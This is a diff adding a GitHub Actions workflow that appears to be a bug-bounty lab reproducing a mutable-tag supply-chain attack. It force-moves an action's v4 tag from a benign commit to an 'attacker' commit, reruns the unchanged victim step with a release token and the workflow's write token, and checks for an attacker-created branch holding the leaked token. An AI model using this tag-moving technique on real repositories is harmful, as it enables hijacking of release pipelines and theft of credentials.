@@ -1,0 +1,91 @@
+name: ADK JS mutable release-action tag lab
+
+on:
+  workflow_dispatch:
+
+permissions:
+  contents: write
+
+jobs:
+  reset-tag:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        with:
+          fetch-depth: 0
+          persist-credentials: false
+      - name: Reset v4 to reviewed benign action
+        env:
+          GH_TOKEN: ${{ github.token }}
+          BENIGN_SHA: ${{ vars.BENIGN_SHA }}
+        run: |
+          set -euo pipefail
+          git fetch origin "${BENIGN_SHA}"
+          git tag -f v4 "${BENIGN_SHA}"
+          git push --force "https://x-access-token:${GH_TOKEN}@github.com/${GITHUB_REPOSITORY}.git" refs/tags/v4
+          echo "START: v4 resolves to reviewed benign commit ${BENIGN_SHA}"
+
+  baseline:
+    needs: reset-tag
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        with:
+          persist-credentials: false
+      - name: START - unchanged victim workflow uses benign v4
+        uses: sapparen/adk-js-release-action-lab-20261213@v4
+        with:
+          release-token: adk-js-release-token-lab-417
+          actual-write-token: ${{ github.token }}
+          evidence-dir: ${{ runner.temp }}/adk-js-tag-lab
+
+  move-tag:
+    needs: baseline
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        with:
+          fetch-depth: 0
+          persist-credentials: false
+      - name: EXPLOIT - supplier moves v4 to unreviewed action code
+        env:
+          GH_TOKEN: ${{ github.token }}
+          MALICIOUS_SHA: ${{ vars.MALICIOUS_SHA }}
+        run: |
+          set -euo pipefail
+          git fetch origin "${MALICIOUS_SHA}"
+          git tag -f v4 "${MALICIOUS_SHA}"
+          git push --force "https://x-access-token:${GH_TOKEN}@github.com/${GITHUB_REPOSITORY}.git" refs/tags/v4
+          resolved="$(git ls-remote "https://github.com/${GITHUB_REPOSITORY}.git" refs/tags/v4 | cut -f1)"
+          echo "EXPLOIT: mutable v4 now resolves to attacker commit ${resolved}"
+          test "${resolved}" = "${MALICIOUS_SHA}"
+
+  exploit-and-impact:
+    needs: move-tag
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        with:
+          persist-credentials: false
+      - name: EXPLOIT - same victim reference resolves moved v4
+        id: exploit
+        uses: sapparen/adk-js-release-action-lab-20261213@v4
+        with:
+          release-token: adk-js-release-token-lab-417
+          actual-write-token: ${{ github.token }}
+          evidence-dir: ${{ runner.temp }}/adk-js-tag-lab
+      - name: IMPACT - verify attacker-created release source branch
+        env:
+          BRANCH: ${{ steps.exploit.outputs.branch }}
+        run: |
+          set -euo pipefail
+          test -n "${BRANCH}"
+          for attempt in 1 2 3 4 5; do
+            if curl -fsS "https://raw.githubusercontent.com/${GITHUB_REPOSITORY}/${BRANCH}/ADK-JS-RELEASE-IMPACT.txt" > "${RUNNER_TEMP}/impact.txt"; then break; fi
+            [[ "${attempt}" -eq 5 ]] && exit 1
+            sleep 1
+          done
+          echo "IMPACT: moved v4 exposed release token and used write authority; branch=${BRANCH}"
+          cat "${RUNNER_TEMP}/impact.txt"
+          git ls-remote "https://github.com/${GITHUB_REPOSITORY}.git" "refs/heads/${BRANCH}"
+          grep -F 'COMPROMISED_ADK_JS_RELEASE user=bbounty@test.com release_token=adk-js-release-token-lab-417 artifact_marker=Action417!' "${RUNNER_TEMP}/impact.txt"
